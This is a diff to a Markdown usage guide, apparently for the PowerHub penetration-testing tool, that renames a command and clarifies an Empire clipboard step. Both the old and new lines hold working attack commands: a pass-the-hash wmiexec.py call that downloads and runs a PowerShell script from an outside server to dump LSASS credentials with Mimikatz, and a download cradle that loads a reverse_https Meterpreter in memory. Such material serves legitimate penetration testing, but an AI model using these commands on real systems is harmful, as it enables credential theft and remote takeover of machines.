@@ -9,7 +9,7 @@ LSASS creds with [Mimikatz](https://github.com/gentilkiwi/mimikatz) via [Impacke
 ```
 wmiexec.py -hashes :deadbeef0000000000000000deadbeef \
     ./administrator@10.0.1.4  \
-    'powershell -c "$K=new-object net.webclient;IEX $K.downloadstring(\"http://10.0.100.13:8000/0\"); lhm Mimikatz; Invoke-Mimikatz | pth -Name mimikatz.txt "'
+    'powershell -c "$K=new-object net.webclient;IEX $K.downloadstring(\"http://10.0.100.13:8000/0\"); ghm Mimikatz; Invoke-Mimikatz | pth -Name mimikatz.txt "'
 ```
 
 ## Meterpreter
@@ -18,11 +18,11 @@ Let's say you want to execute a meterpreter in memory, then you do this after pl
 
 ```
 PS C:\Users\pentestuser> $K=new-object net.webclient;IEX $K.downloadstring("http://10.0.100.13:8000/0");
-PS C:\Users\pentestuser> lhm ReflectivePEInjection; lhm meterpreter.exe|re
+PS C:\Users\pentestuser> ghm ReflectivePEInjection; ghm meterpreter.exe|re
 ```
 
 It should be a staged Meterpreter to keep the binary sufficiently small. I usually use `windows/x64/meterpreter/reverse_https`.
 
 ## Empire
 
-Add an Empire launcher to the clipboard, then choose the corresponding clipboard ID in the PowerHub cradle builder.
+Add an Empire launcher to the clipboard, then choose the corresponding clipboard ID as "Clip-Exec" in the PowerHub cradle builder.
